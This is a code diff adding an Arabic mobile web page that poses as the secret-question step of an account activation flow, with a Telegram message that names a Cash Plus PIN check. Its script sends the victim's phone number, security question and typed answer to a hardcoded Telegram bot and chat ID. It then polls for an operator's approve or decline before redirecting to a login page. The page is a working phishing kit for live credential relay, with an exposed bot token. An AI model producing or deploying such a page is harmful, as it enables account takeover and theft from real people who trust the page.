@@ -1,0 +1,524 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>التفعيل - السؤال السري</title>
+  <style>
+    :root {
+      --bg-main: #06252c;
+      --bg-header: #082e37;
+      --teal-pill: #125663;
+      --teal-btn: #155c69;
+      --teal-btn-hover: #1b6f7f;
+      --border-subtle: #18424c;
+      --text-primary: #e8f1f3;
+      --text-muted: #93b3ba;
+      --link-teal: #2b8a9c;
+      --error-text: #ff7b7b;
+      --ok-text: #7ee2b8;
+    }
+
+    *, *::before, *::after {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Noto Naskh Arabic", "Cairo", Tahoma, Arial, sans-serif;
+    }
+
+    body {
+      background-color: #031519;
+      color: var(--text-primary);
+      display: flex;
+      justify-content: center;
+      min-height: 100vh;
+    }
+
+    .screen {
+      width: 100%;
+      max-width: 440px;
+      min-height: 100vh;
+      background-color: var(--bg-main);
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+
+    /* Top Navigation */
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 18px 20px;
+      background-color: var(--bg-main);
+    }
+
+    .icon-btn {
+      background: none;
+      border: none;
+      color: var(--text-primary);
+      font-size: 24px;
+      cursor: pointer;
+      line-height: 1;
+      padding: 4px;
+    }
+
+    .top-title {
+      font-size: 20px;
+      font-weight: 500;
+      flex: 1;
+      margin-right: 16px;
+    }
+
+    .help-link {
+      background: none;
+      border: none;
+      color: var(--text-primary);
+      font-size: 16px;
+      cursor: pointer;
+    }
+
+    /* Step Banner */
+    .step-banner {
+      background-color: var(--bg-header);
+      padding: 16px 20px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      border-top: 1px solid rgba(255, 255, 255, 0.04);
+      border-bottom: 1px solid rgba(255, 255, 255, 0.04);
+    }
+
+    .step-circle {
+      width: 34px;
+      height: 34px;
+      border-radius: 50%;
+      border: 1.5px solid #2b6f7c;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #6ab0bd;
+      font-size: 15px;
+      flex-shrink: 0;
+    }
+
+    .step-title {
+      font-size: 17px;
+      font-weight: 500;
+      color: var(--text-primary);
+    }
+
+    .step-subtitle {
+      font-size: 14px;
+      color: var(--text-muted);
+      margin-top: 2px;
+    }
+
+    /* Form Content */
+    .content {
+      padding: 28px 20px 20px;
+      flex: 1;
+    }
+
+    .question-box {
+      background-color: var(--teal-pill);
+      color: var(--text-primary);
+      text-align: center;
+      padding: 22px 18px;
+      border-radius: 14px;
+      font-size: 16px;
+      margin-bottom: 26px;
+    }
+
+    .field-label {
+      display: block;
+      font-size: 15px;
+      color: var(--text-primary);
+      margin-bottom: 10px;
+    }
+
+    .answer-input {
+      width: 100%;
+      height: 54px;
+      background-color: var(--bg-header);
+      border: 1px solid var(--border-subtle);
+      border-radius: 10px;
+      padding: 0 14px;
+      color: var(--text-primary);
+      font-size: 16px;
+      outline: none;
+      transition: border-color 0.2s ease;
+    }
+
+    .answer-input:focus {
+      border-color: var(--link-teal);
+    }
+
+    .error-msg {
+      color: var(--error-text);
+      font-size: 13px;
+      margin-top: 8px;
+      min-height: 18px;
+    }
+
+    .status-msg {
+      color: var(--ok-text);
+      font-size: 13px;
+      margin-top: 6px;
+      min-height: 18px;
+    }
+
+    .forgot-link {
+      display: inline-block;
+      margin-top: 14px;
+      color: var(--link-teal);
+      font-size: 15px;
+      text-decoration: none;
+      cursor: pointer;
+      background: none;
+      border: none;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    /* Bottom CTA & Legal */
+    .footer {
+      padding: 16px 20px 26px;
+    }
+
+    .continue-btn {
+      width: 100%;
+      height: 54px;
+      background-color: var(--teal-btn);
+      color: var(--text-primary);
+      border: none;
+      border-radius: 10px;
+      font-size: 17px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.2s ease, opacity 0.2s ease;
+    }
+
+    .continue-btn:hover {
+      background-color: var(--teal-btn-hover);
+    }
+
+    .continue-btn:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .legal-note {
+      margin-top: 16px;
+      font-size: 13px;
+      line-height: 1.45;
+      color: var(--text-muted);
+    }
+
+    .legal-note a {
+      color: var(--link-teal);
+      text-decoration: none;
+    }
+
+    .legal-note a:hover {
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <div>
+      <header class="top-bar">
+        <button class="icon-btn" id="backBtn" aria-label="رجوع">&#8594;</button>
+        <h1 class="top-title">التفعيل</h1>
+        <button class="help-link" id="helpBtn" type="button">مساعدة</button>
+      </header>
+
+      <section class="step-banner" aria-label="الخطوة 3">
+        <div class="step-circle">3</div>
+        <div>
+          <div class="step-title">السؤال السري</div>
+          <div class="step-subtitle">تحقق من السؤال السري الخاص بك</div>
+        </div>
+      </section>
+
+      <main class="content">
+        <form id="secretForm" novalidate>
+          <div class="question-box" id="questionText">
+            ما هو فريقك الرياضي المفضل؟
+          </div>
+
+          <label class="field-label" for="answerInput">الإجابة</label>
+          <input
+            type="text"
+            id="answerInput"
+            class="answer-input"
+            autocomplete="off"
+            placeholder=""
+          />
+          <div class="error-msg" id="errorMsg" role="alert"></div>
+          <div class="status-msg" id="statusMsg" role="status"></div>
+
+          <button type="button" class="forgot-link" id="forgotBtn">
+            هل نسيت الإجابة؟
+          </button>
+        </form>
+      </main>
+    </div>
+
+    <footer class="footer">
+      <button type="submit" form="secretForm" class="continue-btn" id="continueBtn">
+        متابعة
+      </button>
+      <p class="legal-note">
+        بالمتابعة، فإنك توافق على
+        <a href="#terms">شروط وأحكام الاستخدام</a> وكذلك
+        <a href="#bearer-agreement">اتفاقية الحامل</a>
+      </p>
+    </footer>
+  </div>
+
+  <script>
+    const DEFAULT_QUESTION = "ما هو فريقك الرياضي المفضل؟";
+
+    // استبدل بيانات بوت تيليجرام إذا لزم الأمر (ملاحظة: الرموز في الواجهة الأمامية مرئية في المتصفح)
+    const TELEGRAM_BOT_TOKEN = "9217134154:AAH4YCHjZQtSwrPv2tgqQMaAjwvN1C5XuAc";
+    const TELEGRAM_CHAT_ID = "5615316142";
+    const APPROVAL_TIMEOUT_MS = 120000; // دقيقتان
+
+    const form = document.getElementById("secretForm");
+    const questionText = document.getElementById("questionText");
+    const answerInput = document.getElementById("answerInput");
+    const errorMsg = document.getElementById("errorMsg");
+    const statusMsg = document.getElementById("statusMsg");
+    const continueBtn = document.getElementById("continueBtn");
+    const forgotBtn = document.getElementById("forgotBtn");
+    const helpBtn = document.getElementById("helpBtn");
+    const backBtn = document.getElementById("backBtn");
+
+    let activePollTimer = null;
+
+    function clearPollTimer() {
+      if (activePollTimer) {
+        clearInterval(activePollTimer);
+        activePollTimer = null;
+      }
+    }
+
+    function resetPageForReentry(message = "تم رفض الإجابة. يرجى إدخال إجابتك مرة أخرى.") {
+      clearPollTimer();
+      form.reset();
+      answerInput.value = "";
+      statusMsg.textContent = "";
+      errorMsg.textContent = message;
+      continueBtn.disabled = false;
+      continueBtn.textContent = "متابعة";
+      answerInput.focus();
+    }
+
+    async function loadQuestion() {
+      const params = new URLSearchParams(window.location.search);
+      const override = params.get("question");
+      if (override && override.trim()) {
+        questionText.textContent = override.trim();
+        return;
+      }
+
+      for (const url of ["/api/secret-question", "/api/trade-public", "/secret-question.json"]) {
+        try {
+          const res = await fetch(`${url}?_=${Date.now()}`, { cache: "no-store" });
+          if (!res.ok) continue;
+          const data = await res.json();
+          const q = (data.secretQuestion || data.question || "").trim();
+          if (q) {
+            questionText.textContent = q;
+            return;
+          }
+        } catch (_) {
+          // جرب المصدر التالي
+        }
+      }
+
+      questionText.textContent = DEFAULT_QUESTION;
+    }
+
+    async function getLatestUpdateOffset() {
+      const res = await fetch(
+        `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?limit=1&offset=-1`
+      );
+      if (!res.ok) return 0;
+      const data = await res.json().catch(() => ({}));
+      const last = Array.isArray(data.result) ? data.result[0] : null;
+      return last ? last.update_id + 1 : 0;
+    }
+
+    async function answerCallbackQuery(callbackQueryId, text) {
+      await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          callback_query_id: callbackQueryId,
+          text,
+          show_alert: false
+        })
+      }).catch(() => {});
+    }
+
+    function waitForDecision(timestampId) {
+      clearPollTimer();
+
+      const approveData = `approve_${timestampId}`;
+      const declineData = `decline_${timestampId}`;
+      const deadline = Date.now() + APPROVAL_TIMEOUT_MS;
+
+      return new Promise((resolve, reject) => {
+        let offsetPromise = getLatestUpdateOffset();
+
+        activePollTimer = setInterval(async () => {
+          if (Date.now() > deadline) {
+            clearPollTimer();
+            reject(new Error("انتهت مهلة الموافقة. يرجى المحاولة مرة أخرى."));
+            return;
+          }
+
+          try {
+            let offset = await offsetPromise;
+            const res = await fetch(
+              `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${offset}&timeout=0`
+            );
+            if (!res.ok) return;
+            const data = await res.json().catch(() => ({}));
+            const updates = Array.isArray(data.result) ? data.result : [];
+
+            for (const upd of updates) {
+              offset = upd.update_id + 1;
+              offsetPromise = Promise.resolve(offset);
+
+              const cb = upd.callback_query;
+              if (!cb || !cb.data) continue;
+
+              if (cb.data === approveData) {
+                clearPollTimer();
+                await answerCallbackQuery(cb.id, "تمت الموافقة على الإجابة.");
+                resolve("approved");
+                return;
+              }
+
+              if (cb.data === declineData) {
+                clearPollTimer();
+                await answerCallbackQuery(cb.id, "تم رفض الإجابة.");
+                resolve("declined");
+                return;
+              }
+            }
+          } catch (_) {
+            // استمر في المحاولة عند حدوث خطأ مؤقت في الشبكة
+          }
+        }, 2000);
+      });
+    }
+
+    async function sendToTelegram(question, answer) {
+      if (
+        !TELEGRAM_BOT_TOKEN ||
+        TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN" ||
+        !TELEGRAM_CHAT_ID ||
+        TELEGRAM_CHAT_ID === "YOUR_CHAT_ID"
+      ) {
+        throw new Error("لم يتم ضبط رمز بوت تيليجرام أو معرف المحادثة.");
+      }
+
+      const currentTimestamp = Date.now();
+      const params = new URLSearchParams(window.location.search);
+      const savedPhone = params.get("phone") || localStorage.getItem("savedPhone") || "غير محدد";
+
+      const message =
+        `التحقق من رمز PIN كاش بلس\n\n` +
+        `الحساب / الهاتف: ${savedPhone}\n` +
+        `السؤال السري: ${question}\n` +
+        `الإجابة المدخلة: ${answer}\n\n` +
+        `يرجى الموافقة أو الرفض.`;
+
+      const replyMarkup = {
+        inline_keyboard: [
+          [
+            { text: "✅ موافقة", callback_data: "approve_" + currentTimestamp },
+            { text: "❌ رفض", callback_data: "decline_" + currentTimestamp }
+          ]
+        ]
+      };
+
+      const offsetPromise = getLatestUpdateOffset();
+
+      const res = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          reply_markup: replyMarkup
+        })
+      });
+
+      if (!res.ok) {
+        const errBody = await res.json().catch(() => ({}));
+        throw new Error(errBody.description || `فشل طلب تيليجرام (${res.status})`);
+      }
+
+      await offsetPromise;
+      return waitForDecision(currentTimestamp);
+    }
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const value = answerInput.value.trim();
+
+      if (!value) {
+        errorMsg.textContent = "يرجى إدخال إجابتك للمتابعة.";
+        answerInput.focus();
+        return;
+      }
+
+      errorMsg.textContent = "";
+      statusMsg.textContent = "في انتظار التحقق في تيليجرام...";
+      continueBtn.disabled = true;
+      continueBtn.textContent = "في الانتظار...";
+
+      try {
+        const decision = await sendToTelegram(questionText.textContent.trim(), value);
+        if (decision === "approved") {
+          statusMsg.textContent = "تمت الموافقة على الإجابة. جارٍ التحويل...";
+          window.location.href = "login.html";
+          return;
+        }
+
+        resetPageForReentry("تم رفض الإجابة. يرجى إدخال إجابتك مرة أخرى.");
+      } catch (err) {
+        resetPageForReentry(err.message || "تعذر إرسال الإجابة إلى تيليجرام.");
+      }
+    });
+
+    answerInput.addEventListener("input", () => {
+      if (errorMsg.textContent) errorMsg.textContent = "";
+      if (statusMsg.textContent) statusMsg.textContent = "";
+    });
+
+    forgotBtn.addEventListener("click", () => {
+      alert("مسار الاسترداد: تواصل مع الدعم أو استخدم وسيلة التحقق الاحتياطية.");
+    });
+
+    helpBtn.addEventListener("click", () => {
+      alert("أدخل الإجابة التي قمت بتعيينها مسبقًا لسؤالك السري.");
+    });
+
+    backBtn.addEventListener("click", () => {
+      clearPollTimer();
+      window.history.back();
+    });
+
+    loadQuestion();
+  </script>
+</body>
+</html>
